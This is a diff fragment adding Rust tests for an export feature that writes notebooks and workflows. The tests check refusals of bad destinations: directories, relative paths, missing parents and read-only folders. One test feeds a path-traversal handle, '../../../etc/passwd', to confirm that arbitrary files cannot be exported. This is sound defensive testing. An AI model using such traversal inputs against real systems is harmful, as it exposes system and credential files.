+            let path = add_a_notebook(&project, "database.md", &ran_notebook("blk_gone"));
+            let out = tempfile::TempDir::new().expect("a temporary directory");
+            let to = destination(&out, "database.md");
+
+            let written = export_notebook(&store, project.path(), &path, &to, true)
+                .expect("the notebook exported");
+            let landed = std::fs::read_to_string(&written.path).expect("the exported file");
+
+            assert!(
+                landed.contains("Recorded here: succeeded · exit 0"),
+                "{landed}"
+            );
+            assert!(
+                landed.contains("Block blk_gone is not in this machine's history"),
+                "{landed}"
+            );
+            assert!(
+                landed.contains("may have passed the history retention setting"),
+                "{landed}"
+            );
+            assert_eq!((written.runs_written, written.runs_unresolved), (0, 1));
+        }
+
+        #[test]
+        fn a_destination_that_cannot_be_written_is_refused_with_the_reason_and_leaves_nothing() {
+            // Three refusals, each naming what a reader can act on. The last is the one
+            // worth driving for real: `fs::write` reports a permission failure and the
+            // sentence has to carry both the path and the operating system's own words,
+            // because "export failed" leaves somebody looking at a directory they own.
+            let project = testbed();
+            let out = tempfile::TempDir::new().expect("a temporary directory");
+
+            let a_directory = export_workflow(
+                project.path(),
+                "workflows/release.yaml",
+                &scratch(&out).display().to_string(),
+            )
+            .expect_err("a directory was written to as a file");
+            assert_eq!(a_directory.code, "bad_destination");
+            assert!(
+                a_directory.message.contains("is a directory"),
+                "{a_directory:?}"
+            );
+
+            let relative =
+                export_workflow(project.path(), "workflows/release.yaml", "release.yaml")
+                    .expect_err("a relative destination was accepted");
+            assert_eq!(relative.code, "bad_destination");
+            assert!(
+                relative.message.contains("not an absolute path"),
+                "{relative:?}"
+            );
+
+            let missing = export_workflow(
+                project.path(),
+                "workflows/release.yaml",
+                &scratch(&out)
+                    .join("no/such/directory/release.yaml")
+                    .display()
+                    .to_string(),
+            )
+            .expect_err("a path with no parent directory was written");
+            assert_eq!(missing.code, "export_not_written");
+            assert!(missing.message.contains("release.yaml"), "{missing:?}");
+
+            refused_by_permissions(&project, &out);
+        }
+
+        /// The permission case, driven against a real read-only directory.
+        ///
+        /// Its own function because it has a reason to do nothing: a suite running as
+        /// root can write into a mode 0o555 directory, so the refusal under test cannot
+        /// happen there. That is probed rather than assumed — a `geteuid` check would
+        /// need a dependency, and the probe answers the question that actually matters.
+        #[cfg(unix)]
+        fn refused_by_permissions(project: &tempfile::TempDir, out: &tempfile::TempDir) {
+            use std::os::unix::fs::PermissionsExt;
+
+            let locked = scratch(out).join("locked");
+            std::fs::create_dir_all(&locked).expect("the directory");
+            std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o555))
+                .expect("make it read-only");
+
+            let probe = locked.join("probe");
+            let enforced = std::fs::write(&probe, b"").is_err();
+            let outcome = export_workflow(
+                project.path(),
+                "workflows/release.yaml",
+                &locked.join("release.yaml").display().to_string(),
+            );
+
+            // Put back before asserting, so a failure here does not also fail the
+            // temporary directory's own cleanup.
+            std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o755))
+                .expect("put the permissions back");
+            if !enforced {
+                let _ = std::fs::remove_file(&probe);
+                return;
+            }
+
+            let refused = outcome.expect_err("a read-only directory was written into");
+            assert_eq!(refused.code, "export_not_written");
+            assert!(
+                refused.message.contains("release.yaml"),
+                "the refusal does not name the file: {refused:?}"
+            );
+            assert!(
+                refused.message.contains("denied") || refused.message.contains("Permission"),
+                "the refusal does not carry the system's own reason: {refused:?}"
+            );
+            assert!(
+                !locked.join("release.yaml").exists(),
+                "the refusal left a file behind"
+            );
+        }
+
+        #[cfg(not(unix))]
+        fn refused_by_permissions(_project: &tempfile::TempDir, _out: &tempfile::TempDir) {}
+
+        #[test]
+        fn an_export_names_a_document_the_project_committed_and_nothing_else() {
+            // The other half of the bound on an unconfined destination: the *contents*
+            // are never the caller's. A handle that names no document in `.tervin/` is
+            // refused before anything is written, so this route cannot be used to copy an
+            // arbitrary file to an arbitrary place.
+            let project = testbed();
+            let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+            let out = tempfile::TempDir::new().expect("a temporary directory");
+            let to = destination(&out, "stolen");
+
+            for handle in [
+                "../../../etc/passwd",
+                "workflows/nope.yaml",
+                "commands.toml",
+            ] {
+                let refused = export_workflow(project.path(), handle, &to)
+                    .expect_err("{handle} was exported as a workflow");
+                assert_eq!(refused.code, "no_such_workflow", "{handle}: {refused:?}");
+            }
+            for handle in ["../../../etc/passwd", "notebooks/nope.md"] {
+                let refused = export_notebook(&store, project.path(), handle, &to, true)
+                    .expect_err("{handle} was exported as a notebook");
+                assert_eq!(refused.code, "no_such_notebook", "{handle}: {refused:?}");
+            }
+            assert!(
+                !PathBuf::from(&to).exists(),
+                "a refused export wrote a file anyway"
+            );
+        }
     }
 }
